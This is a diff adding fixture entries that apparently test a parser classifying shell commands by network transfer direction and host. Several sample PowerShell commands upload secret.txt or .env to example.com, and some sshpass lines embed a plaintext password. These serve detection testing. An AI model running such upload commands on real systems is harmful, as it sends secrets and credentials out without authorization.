@@ -9794,6 +9794,993 @@
      }
     ]
    }
+  },
+  {
+   "command": "sshpass -p hunter2 scp build.zip prod:/srv",
+   "transfer": {
+    "tool": "scp",
+    "endpoints": [
+     {
+      "direction": "out",
+      "host": "prod",
+      "resolved_host": "10.0.4.12",
+      "address": "private"
+     }
+    ]
+   }
+  },
+  {
+   "command": "sshpass -phunter2 rsync -a ./dist prod:/srv",
+   "transfer": {
+    "tool": "rsync",
+    "endpoints": [
+     {
+      "direction": "out",
+      "host": "prod",
+      "resolved_host": "10.0.4.12",
+      "address": "private"
+     }
+    ]
+   }
+  },
+  {
+   "command": "sshpass -e ssh prod \"tar x -C /srv\" < site.tar",
+   "transfer": {
+    "tool": "ssh",
+    "endpoints": [
+     {
+      "direction": "out",
+      "host": "prod",
+      "resolved_host": "10.0.4.12",
+      "address": "private"
+     }
+    ]
+   }
+  },
+  {
+   "command": "sshpass -ep scp prod:/var/log/app.log .",
+   "transfer": {
+    "tool": "scp",
+    "endpoints": [
+     {
+      "direction": "in",
+      "host": "prod",
+      "resolved_host": "10.0.4.12",
+      "address": "private"
+     }
+    ]
+   }
+  },
+  {
+   "command": "sshpass -v -f ~/.pw -P assword: sftp prod:/etc/hosts ./hosts",
+   "transfer": {
+    "tool": "sftp",
+    "endpoints": [
+     {
+      "direction": "in",
+      "host": "prod",
+      "resolved_host": "10.0.4.12",
+      "address": "private"
+     }
+    ]
+   }
+  },
+  {
+   "command": "sshpass -d3 scp build.zip example.com:/srv",
+   "transfer": {
+    "tool": "scp",
+    "endpoints": [
+     {
+      "direction": "out",
+      "host": "example.com",
+      "resolved_host": "example.com",
+      "address": "public"
+     }
+    ]
+   }
+  },
+  {
+   "command": "timeout 30 sshpass -p hunter2 -- scp build.zip prod:/srv",
+   "transfer": {
+    "tool": "scp",
+    "endpoints": [
+     {
+      "direction": "out",
+      "host": "prod",
+      "resolved_host": "10.0.4.12",
+      "address": "private"
+     }
+    ]
+   }
+  },
+  {
+   "command": "sshpass -p hunter2 ls /srv",
+   "transfer": null
+  },
+  {
+   "command": "powershell -NoProfile -Command \"$r = Invoke-RestMethod -Uri https://example.com/api -Method Post -Body $b; $r.id\"",
+   "transfer": {
+    "tool": "powershell",
+    "endpoints": [
+     {
+      "direction": "out",
+      "host": "example.com",
+      "resolved_host": "example.com",
+      "address": "public"
+     }
+    ]
+   }
+  },
+  {
+   "command": "pwsh -c 'try { iwr https://files.acme-infra.net/a.zip -OutFile a.zip } catch { exit 1 } finally { Write-Host done }'",
+   "transfer": {
+    "tool": "powershell",
+    "endpoints": [
+     {
+      "direction": "in",
+      "host": "files.acme-infra.net",
+      "resolved_host": "files.acme-infra.net",
+      "address": "private"
+     }
+    ]
+   }
+  },
+  {
+   "command": "powershell -Command 'Get-ChildItem *.zip | ForEach-Object { iwr https://example.com/up -InFile $_.FullName -Method Put }'",
+   "transfer": {
+    "tool": "powershell",
+    "endpoints": [
+     {
+      "direction": "out",
+      "host": "example.com",
+      "resolved_host": "example.com",
+      "address": "public"
+     }
+    ]
+   }
+  },
+  {
+   "command": "powershell -Command '[string]$global:page = irm https://example.com/x'",
+   "transfer": {
+    "tool": "powershell",
+    "endpoints": [
+     {
+      "direction": "in",
+      "host": "example.com",
+      "resolved_host": "example.com",
+      "address": "public"
+     }
+    ]
+   }
+  },
+  {
+   "command": "powershell -Command 'Invoke-RestMethod -Headers @{A=\"x\"; B=\"y\"} -Uri https://example.com/x'",
+   "transfer": {
+    "tool": "powershell",
+    "endpoints": [
+     {
+      "direction": "in",
+      "host": "example.com",
+      "resolved_host": "example.com",
+      "address": "public"
+     }
+    ]
+   }
+  },
+  {
+   "command": "powershell -Command '$p = @{Uri=\"https://example.com/x\"}; Invoke-RestMethod @p'",
+   "transfer": null
+  },
+  {
+   "command": "powershell -Command 'Write-Host \"${env:TEMP}\"; if ($ok) { irm https://example.com/x }'",
+   "transfer": {
+    "tool": "powershell",
+    "endpoints": [
+     {
+      "direction": "in",
+      "host": "example.com",
+      "resolved_host": "example.com",
+      "address": "public"
+     }
+    ]
+   }
+  },
+  {
+   "command": "powershell -Command '$callback = { irm https://example.com/upload -InFile secret.txt }'",
+   "transfer": {
+    "tool": "powershell",
+    "endpoints": [
+     {
+      "host": "example.com",
+      "resolved_host": "example.com",
+      "address": "unresolved"
+     }
+    ]
+   }
+  },
+  {
+   "command": "powershell -Command '[scriptblock]$script:send = {\n  iwr https://files.acme-infra.net/up -InFile a.zip -Method Put\n}\nirm https://example.com/x'",
+   "transfer": {
+    "tool": "powershell",
+    "endpoints": [
+     {
+      "host": "files.acme-infra.net",
+      "resolved_host": "files.acme-infra.net",
+      "address": "unresolved"
+     },
+     {
+      "direction": "in",
+      "host": "example.com",
+      "resolved_host": "example.com",
+      "address": "public"
+     }
+    ]
+   }
+  },
+  {
+   "command": "powershell -Command 'try { irm https://example.com/x } catch { exit 1 }; irm https://files.acme-infra.net/x'",
+   "transfer": {
+    "tool": "powershell",
+    "endpoints": [
+     {
+      "direction": "in",
+      "host": "example.com",
+      "resolved_host": "example.com",
+      "address": "public"
+     },
+     {
+      "direction": "in",
+      "host": "files.acme-infra.net",
+      "resolved_host": "files.acme-infra.net",
+      "address": "private"
+     }
+    ]
+   }
+  },
+  {
+   "command": "powershell -Command 'try { irm https://example.com/x } catch { Write-Error $_; EXIT 1 } finally { Write-Host done }; irm https://files.acme-infra.net/x'",
+   "transfer": {
+    "tool": "powershell",
+    "endpoints": [
+     {
+      "direction": "in",
+      "host": "example.com",
+      "resolved_host": "example.com",
+      "address": "public"
+     },
+     {
+      "direction": "in",
+      "host": "files.acme-infra.net",
+      "resolved_host": "files.acme-infra.net",
+      "address": "private"
+     }
+    ]
+   }
+  },
+  {
+   "command": "powershell -Command 'if ($ok) { irm https://example.com/x } else { exit }; irm https://files.acme-infra.net/x'",
+   "transfer": {
+    "tool": "powershell",
+    "endpoints": [
+     {
+      "direction": "in",
+      "host": "example.com",
+      "resolved_host": "example.com",
+      "address": "public"
+     },
+     {
+      "direction": "in",
+      "host": "files.acme-infra.net",
+      "resolved_host": "files.acme-infra.net",
+      "address": "private"
+     }
+    ]
+   }
+  },
+  {
+   "command": "powershell -Command 'function Send-Dump { return irm https://example.com/up -Method Post -Body $b }; Send-Dump'",
+   "transfer": {
+    "tool": "powershell",
+    "endpoints": [
+     {
+      "direction": "out",
+      "host": "example.com",
+      "resolved_host": "example.com",
+      "address": "public"
+     }
+    ]
+   }
+  },
+  {
+   "command": "powershell -Command '($resp = Invoke-RestMethod -Uri https://example.com/api -Method Post -Body $b).id'",
+   "transfer": {
+    "tool": "powershell",
+    "endpoints": [
+     {
+      "direction": "out",
+      "host": "example.com",
+      "resolved_host": "example.com",
+      "address": "public"
+     }
+    ]
+   }
+  },
+  {
+   "command": "powershell -Command '($r = irm https://example.com/api).Content'",
+   "transfer": {
+    "tool": "powershell",
+    "endpoints": [
+     {
+      "direction": "in",
+      "host": "example.com",
+      "resolved_host": "example.com",
+      "address": "public"
+     }
+    ]
+   }
+  },
+  {
+   "command": "powershell -Command '$x=@{}; Invoke-RestMethod -Uri https://example.com/up -Method Post -InFile .env @x'",
+   "transfer": {
+    "tool": "powershell",
+    "endpoints": [
+     {
+      "direction": "out",
+      "host": "example.com",
+      "resolved_host": "example.com",
+      "address": "public"
+     }
+    ]
+   }
+  },
+  {
+   "command": "powershell -Command 'Invoke-RestMethod https://example.com/api @headers'",
+   "transfer": {
+    "tool": "powershell",
+    "endpoints": [
+     {
+      "host": "example.com",
+      "resolved_host": "example.com",
+      "address": "public"
+     }
+    ]
+   }
+  },
+  {
+   "command": "powershell -Command '$sb = { iwr https://example.com/x -OutFile x }'",
+   "transfer": {
+    "tool": "powershell",
+    "endpoints": [
+     {
+      "host": "example.com",
+      "resolved_host": "example.com",
+      "address": "unresolved"
+     }
+    ]
+   }
+  },
+  {
+   "command": "powershell -Command 'Start-Job -ScriptBlock { iwr https://example.com/x -OutFile x }'",
+   "transfer": {
+    "tool": "powershell",
+    "endpoints": [
+     {
+      "direction": "in",
+      "host": "example.com",
+      "resolved_host": "example.com",
+      "address": "public"
+     }
+    ]
+   }
+  },
+  {
+   "command": "powershell -Command 'if ($ok) { irm https://example.com/x } else { irm https://files.acme-infra.net/x }'",
+   "transfer": {
+    "tool": "powershell",
+    "endpoints": [
+     {
+      "direction": "in",
+      "host": "example.com",
+      "resolved_host": "example.com",
+      "address": "public"
+     },
+     {
+      "host": "files.acme-infra.net",
+      "resolved_host": "files.acme-infra.net",
+      "address": "unresolved"
+     }
+    ]
+   }
+  },
+  {
+   "command": "powershell -Command 'irm https://example.com/x  # later: { irm https://files.acme-infra.net/y -InFile s }'",
+   "transfer": {
+    "tool": "powershell",
+    "endpoints": [
+     {
+      "direction": "in",
+      "host": "example.com",
+      "resolved_host": "example.com",
+      "address": "public"
+     }
+    ]
+   }
+  },
+  {
+   "command": "powershell -Command '<# old: { irm https://files.acme-infra.net/y -InFile s } #> irm https://example.com/x'",
+   "transfer": {
+    "tool": "powershell",
+    "endpoints": [
+     {
+      "direction": "in",
+      "host": "example.com",
+      "resolved_host": "example.com",
+      "address": "public"
+     }
+    ]
+   }
+  },
+  {
+   "command": "powershell -Command 'irm https://example.com/x#frag'",
+   "transfer": {
+    "tool": "powershell",
+    "endpoints": [
+     {
+      "direction": "in",
+      "host": "example.com",
+      "resolved_host": "example.com",
+      "address": "public"
+     }
+    ]
+   }
+  },
+  {
+   "command": "powershell -Command '$cb = { irm https://example.com/up -InFile s }; & $cb'",
+   "transfer": {
+    "tool": "powershell",
+    "endpoints": [
+     {
+      "direction": "out",
+      "host": "example.com",
+      "resolved_host": "example.com",
+      "address": "public"
+     }
+    ]
+   }
+  },
+  {
+   "command": "powershell -Command '$Upload = { irm https://example.com/up -InFile s }; . $upload'",
+   "transfer": {
+    "tool": "powershell",
+    "endpoints": [
+     {
+      "direction": "out",
+      "host": "example.com",
+      "resolved_host": "example.com",
+      "address": "public"
+     }
+    ]
+   }
+  },
+  {
+   "command": "powershell -Command '$script:cb = { irm https://example.com/up -InFile s }; $cb.Invoke()'",
+   "transfer": {
+    "tool": "powershell",
+    "endpoints": [
+     {
+      "direction": "out",
+      "host": "example.com",
+      "resolved_host": "example.com",
+      "address": "public"
+     }
+    ]
+   }
+  },
+  {
+   "command": "powershell -Command '${cb} = { irm https://example.com/up -InFile s }; Invoke-Command -ScriptBlock $cb'",
+   "transfer": {
+    "tool": "powershell",
+    "endpoints": [
+     {
+      "direction": "out",
+      "host": "example.com",
+      "resolved_host": "example.com",
+      "address": "public"
+     }
+    ]
+   }
+  },
+  {
+   "command": "powershell -Command '$cb = { irm https://example.com/up -InFile s }; Start-Job -ScriptBlock $cb'",
+   "transfer": {
+    "tool": "powershell",
+    "endpoints": [
+     {
+      "direction": "out",
+      "host": "example.com",
+      "resolved_host": "example.com",
+      "address": "public"
+     }
+    ]
+   }
+  },
+  {
+   "command": "powershell -Command '$cb = { irm https://example.com/up -InFile s }; Write-Host $cbx'",
+   "transfer": {
+    "tool": "powershell",
+    "endpoints": [
+     {
+      "host": "example.com",
+      "resolved_host": "example.com",
+      "address": "unresolved"
+     }
+    ]
+   }
+  },
+  {
+   "command": "powershell -Command \"\\$cb = { irm https://example.com/up -InFile s }; Write-Host '\\$cb'\"",
+   "transfer": {
+    "tool": "powershell",
+    "endpoints": [
+     {
+      "host": "example.com",
+      "resolved_host": "example.com",
+      "address": "unresolved"
+     }
+    ]
+   }
+  },
+  {
+   "command": "powershell -Command \"\\$cb = { irm https://example.com/up -InFile s }; Write-Host \\\"cost is \\`\\$cb\\\"\"",
+   "transfer": {
+    "tool": "powershell",
+    "endpoints": [
+     {
+      "host": "example.com",
+      "resolved_host": "example.com",
+      "address": "unresolved"
+     }
+    ]
+   }
+  },
+  {
+   "command": "powershell -Command \"\\$cb = { irm https://example.com/up -InFile s }; \\$cb = \\\"plain\\\"; Write-Host \\$cb\"",
+   "transfer": {
+    "tool": "powershell",
+    "endpoints": [
+     {
+      "host": "example.com",
+      "resolved_host": "example.com",
+      "address": "unresolved"
+     }
+    ]
+   }
+  },
+  {
+   "command": "powershell -Command \"\\$cb = { irm https://example.com/up -InFile s }; \\$cb = { irm https://files.acme-infra.net/up -InFile b }; & \\$cb\"",
+   "transfer": {
+    "tool": "powershell",
+    "endpoints": [
+     {
+      "host": "example.com",
+      "resolved_host": "example.com",
+      "address": "unresolved"
+     },
+     {
+      "direction": "out",
+      "host": "files.acme-infra.net",
+      "resolved_host": "files.acme-infra.net",
+      "address": "private"
+     }
+    ]
+   }
+  },
+  {
+   "command": "powershell -Command \"\\$cb = { irm https://example.com/up -InFile s }; Invoke-Expression \\\"& \\$cb\\\"\"",
+   "transfer": {
+    "tool": "powershell",
+    "endpoints": [
+     {
+      "direction": "out",
+      "host": "example.com",
+      "resolved_host": "example.com",
+      "address": "public"
+     }
+    ]
+   }
+  },
+  {
+   "command": "powershell -Command \"Invoke-Command -ComputerName srv1 -ScriptBlock { irm https://example.com/up -InFile s }\"",
+   "transfer": {
+    "tool": "powershell",
+    "endpoints": [
+     {
+      "host": "example.com",
+      "resolved_host": "example.com",
+      "address": "unresolved"
+     }
+    ]
+   }
+  },
+  {
+   "command": "powershell -Command \"Invoke-Command -Session \\$s { irm https://example.com/up -InFile s }\"",
+   "transfer": {
+    "tool": "powershell",
+    "endpoints": [
+     {
+      "host": "example.com",
+      "resolved_host": "example.com",
+      "address": "unresolved"
+     }
+    ]
+   }
+  },
+  {
+   "command": "powershell -Command \"Invoke-Command -ScriptBlock { irm https://example.com/up -InFile s }\"",
+   "transfer": {
+    "tool": "powershell",
+    "endpoints": [
+     {
+      "direction": "out",
+      "host": "example.com",
+      "resolved_host": "example.com",
+      "address": "public"
+     }
+    ]
+   }
+  },
+  {
+   "command": "powershell -Command \"Invoke-Command -ScriptBlock { irm https://example.com/up -InFile s } -ComputerName srv1\"",
+   "transfer": {
+    "tool": "powershell",
+    "endpoints": [
+     {
+      "host": "example.com",
+      "resolved_host": "example.com",
+      "address": "unresolved"
+     }
+    ]
+   }
+  },
+  {
+   "command": "powershell -Command \"icm { irm https://example.com/up -InFile s } -Session \\$s\"",
+   "transfer": {
+    "tool": "powershell",
+    "endpoints": [
+     {
+      "host": "example.com",
+      "resolved_host": "example.com",
+      "address": "unresolved"
+     }
+    ]
+   }
+  },
+  {
+   "command": "powershell -Command \"\\$r = Invoke-Command -ComputerName srv1 { irm https://example.com/up -InFile s }\"",
+   "transfer": {
+    "tool": "powershell",
+    "endpoints": [
+     {
+      "host": "example.com",
+      "resolved_host": "example.com",
+      "address": "unresolved"
+     }
+    ]
+   }
+  },
+  {
+   "command": "powershell -Command \"Invoke-Command -ScriptBlock { irm https://example.com/up -InFile s }; Test-Connection -ComputerName srv1\"",
+   "transfer": {
+    "tool": "powershell",
+    "endpoints": [
+     {
+      "direction": "out",
+      "host": "example.com",
+      "resolved_host": "example.com",
+      "address": "public"
+     }
+    ]
+   }
+  },
+  {
+   "command": "powershell -Command 'Set-Location C:\\work\\; irm https://example.com/x'",
+   "transfer": {
+    "tool": "powershell",
+    "endpoints": [
+     {
+      "direction": "in",
+      "host": "example.com",
+      "resolved_host": "example.com",
+      "address": "public"
+     }
+    ]
+   }
+  },
+  {
+   "command": "powershell -Command 'Write-Host \"C:\\temp\\\"; irm https://example.com/up -InFile s'",
+   "transfer": {
+    "tool": "powershell",
+    "endpoints": [
+     {
+      "direction": "out",
+      "host": "example.com",
+      "resolved_host": "example.com",
+      "address": "public"
+     }
+    ]
+   }
+  },
+  {
+   "command": "powershell -Command \"\\$a = \\$b = irm https://example.com/x\"",
+   "transfer": {
+    "tool": "powershell",
+    "endpoints": [
+     {
+      "direction": "in",
+      "host": "example.com",
+      "resolved_host": "example.com",
+      "address": "public"
+     }
+    ]
+   }
+  },
+  {
+   "command": "powershell -Command \"\\$a = \\$b = { irm https://example.com/up -InFile s }\"",
+   "transfer": {
+    "tool": "powershell",
+    "endpoints": [
+     {
+      "host": "example.com",
+      "resolved_host": "example.com",
+      "address": "unresolved"
+     }
+    ]
+   }
+  },
+  {
+   "command": "powershell -Command \"\\$a = \\$b = { irm https://example.com/up -InFile s }; & \\$a\"",
+   "transfer": {
+    "tool": "powershell",
+    "endpoints": [
+     {
+      "direction": "out",
+      "host": "example.com",
+      "resolved_host": "example.com",
+      "address": "public"
+     }
+    ]
+   }
+  },
+  {
+   "command": "powershell -Command \"\\$cb = { irm https://example.com/up -InFile s }; Write-Host \\$cb\"",
+   "transfer": {
+    "tool": "powershell",
+    "endpoints": [
+     {
+      "host": "example.com",
+      "resolved_host": "example.com",
+      "address": "unresolved"
+     }
+    ]
+   }
+  },
+  {
+   "command": "powershell -Command \"\\$cb = { irm https://example.com/up -InFile s }; Write-Host \\\"see \\$cb\\\"\"",
+   "transfer": {
+    "tool": "powershell",
+    "endpoints": [
+     {
+      "host": "example.com",
+      "resolved_host": "example.com",
+      "address": "unresolved"
+     }
+    ]
+   }
+  },
+  {
+   "command": "powershell -Command \"\\$cb = { irm https://example.com/up -InFile s }; \\$n = \\$cb.Length\"",
+   "transfer": {
+    "tool": "powershell",
+    "endpoints": [
+     {
+      "host": "example.com",
+      "resolved_host": "example.com",
+      "address": "unresolved"
+     }
+    ]
+   }
+  },
+  {
+   "command": "powershell -Command 'try { irm https://example.com/x } catch { irm https://files.acme-infra.net/up -InFile s }'",
+   "transfer": {
+    "tool": "powershell",
+    "endpoints": [
+     {
+      "direction": "in",
+      "host": "example.com",
+      "resolved_host": "example.com",
+      "address": "public"
+     },
+     {
+      "host": "files.acme-infra.net",
+      "resolved_host": "files.acme-infra.net",
+      "address": "unresolved"
+     }
+    ]
+   }
+  },
+  {
+   "command": "powershell -Command 'if ($ok) { irm https://example.com/x } elseif ($b) { irm https://files.acme-infra.net/x }'",
+   "transfer": {
+    "tool": "powershell",
+    "endpoints": [
+     {
+      "direction": "in",
+      "host": "example.com",
+      "resolved_host": "example.com",
+      "address": "public"
+     },
+     {
+      "host": "files.acme-infra.net",
+      "resolved_host": "files.acme-infra.net",
+      "address": "unresolved"
+     }
+    ]
+   }
+  },
+  {
+   "command": "powershell -Command \"switch (\\$x) { 'a' { irm https://example.com/up -InFile s } }\"",
+   "transfer": {
+    "tool": "powershell",
+    "endpoints": [
+     {
+      "host": "example.com",
+      "resolved_host": "example.com",
+      "address": "unresolved"
+     }
+    ]
+   }
+  },
+  {
+   "command": "powershell -Command \"\\$s0 = { irm https://h0.example/x }; \\$s1 = { irm https://h1.example/x }; \\$s2 = { irm https://h2.example/x }; \\$s3 = { irm https://h3.example/x }; \\$s4 = { irm https://h4.example/x }; \\$s5 = { irm https://h5.example/x }; \\$s6 = { irm https://h6.example/x }; \\$s7 = { irm https://h7.example/x }; \\$s8 = { irm https://h8.example/x }; \\$s9 = { irm https://h9.example/x }; irm https://example.com/x\"",
+   "transfer": {
+    "tool": "powershell",
+    "endpoints": [
+     {
+      "host": "h0.example",
+      "resolved_host": "h0.example",
+      "address": "unresolved"
+     },
+     {
+      "host": "h1.example",
+      "resolved_host": "h1.example",
+      "address": "unresolved"
+     },
+     {
+      "host": "h2.example",
+      "resolved_host": "h2.example",
+      "address": "unresolved"
+     },
+     {
+      "host": "h3.example",
+      "resolved_host": "h3.example",
+      "address": "unresolved"
+     },
+     {
+      "host": "h4.example",
+      "resolved_host": "h4.example",
+      "address": "unresolved"
+     },
+     {
+      "host": "h5.example",
+      "resolved_host": "h5.example",
+      "address": "unresolved"
+     },
+     {
+      "host": "h6.example",
+      "resolved_host": "h6.example",
+      "address": "unresolved"
+     },
+     {
+      "host": "h7.example",
+      "resolved_host": "h7.example",
+      "address": "unresolved"
+     },
+     {
+      "host": "h8.example",
+      "resolved_host": "h8.example",
+      "address": "unresolved"
+     },
+     {
+      "direction": "in",
+      "host": "example.com",
+      "resolved_host": "example.com",
+      "address": "public"
+     }
+    ]
+   }
+  },
+  {
+   "command": "powershell -Command '$x = { curl https://unused.example/x }; irm https://r0.example/x; irm https://r1.example/x; irm https://r2.example/x; irm https://r3.example/x; irm https://r4.example/x; irm https://r5.example/x; irm https://r6.example/x; irm https://r7.example/x; irm https://r8.example/x; irm https://r9.example/x'",
+   "transfer": {
+    "tool": "powershell",
+    "endpoints": [
+     {
+      "direction": "in",
+      "host": "r0.example",
+      "resolved_host": "r0.example",
+      "address": "unresolved"
+     },
+     {
+      "direction": "in",
+      "host": "r1.example",
+      "resolved_host": "r1.example",
+      "address": "unresolved"
+     },
+     {
+      "direction": "in",
+      "host": "r2.example",
+      "resolved_host": "r2.example",
+      "address": "unresolved"
+     },
+     {
+      "direction": "in",
+      "host": "r3.example",
+      "resolved_host": "r3.example",
+      "address": "unresolved"
+     },
+     {
+      "direction": "in",
+      "host": "r4.example",
+      "resolved_host": "r4.example",
+      "address": "unresolved"
+     },
+     {
+      "direction": "in",
+      "host": "r5.example",
+      "resolved_host": "r5.example",
+      "address": "unresolved"
+     },
+     {
+      "direction": "in",
+      "host": "r6.example",
+      "resolved_host": "r6.example",
+      "address": "unresolved"
+     },
+     {
+      "direction": "in",
+      "host": "r7.example",
+      "resolved_host": "r7.example",
+      "address": "unresolved"
+     },
+     {
+      "direction": "in",
+      "host": "r8.example",
+      "resolved_host": "r8.example",
+      "address": "unresolved"
+     },
+     {
+      "direction": "in",
+      "host": "r9.example",
+      "resolved_host": "r9.example",
+      "address": "unresolved"
+     }
+    ]
+   }
+  },
+  {
+   "command": "powershell -Command \"Write-Host \\\"a\\`\\\" #\\\"; irm https://example.com/up -InFile secret.txt\"",
+   "transfer": {
+    "tool": "powershell",
+    "endpoints": [
+     {
+      "direction": "out",
+      "host": "example.com",
+      "resolved_host": "example.com",
+      "address": "public"
+     }
+    ]
+   }
   }
  ]
 }
